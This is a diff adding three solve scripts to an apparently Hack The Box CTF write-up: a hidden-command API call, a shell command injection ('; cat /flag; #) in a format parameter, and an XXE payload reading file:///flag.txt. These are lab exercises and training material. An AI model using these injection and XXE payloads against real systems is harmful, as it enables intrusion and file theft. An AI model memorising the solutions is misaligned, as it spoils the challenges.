@@ -97,6 +97,50 @@ Logic-2.4.50-linux-x64.AppImage --automation --automationPort 10430
 
 Then concatenate the three reference codes found in the warning lines of `uart.csv`.
 
+## 7. Flag Command
+
+```python
+import requests, re
+opts = requests.get("<base>/api/options").json()
+secret = opts["allPossibleCommands"]["secret"][0]
+r = requests.post("<base>/api/monitor", json={"command": secret})
+print(re.search(r"HTB\{[^}]+\}", r.text).group(0))
+```
+
+## 8. TimeKORP
+
+```python
+import requests, re
+r = requests.get("<base>/", params={"format": "'; cat /flag; #"})
+print(re.search(r"HTB\{[^}]+\}", r.text).group(0))
+```
+
+## 9. Jailbreak
+
+```python
+import requests, re
+xml = """<?xml version="1.0"?>
+<!DOCTYPE R [<!ENTITY xxe SYSTEM "file:///flag.txt">]>
+<FirmwareUpdateConfig>
+  <Firmware>
+    <Version>&xxe;</Version>
+    <Description>test</Description>
+    <Checksum type="SHA-256">x</Checksum>
+  </Firmware>
+  <Components>
+    <Component name="navigation">
+      <Version>3.7.2</Version>
+      <Description>test</Description>
+      <Checksum type="SHA-256">x</Checksum>
+    </Component>
+  </Components>
+  <UpdateURL>https://example.com/</UpdateURL>
+</FirmwareUpdateConfig>"""
+r = requests.post("<base>/api/update", data=xml.encode(),
+                  headers={"Content-Type": "application/xml"})
+print(re.search(r"HTB\{[^}]+\}", r.text).group(0))
+```
+
 ## Verification
 
-All six scenarios were solved against the assigned arena instances and the flags were accepted by the CTF platform.
+All nine scenarios were solved against the assigned arena instances and the flags were accepted by the CTF platform.
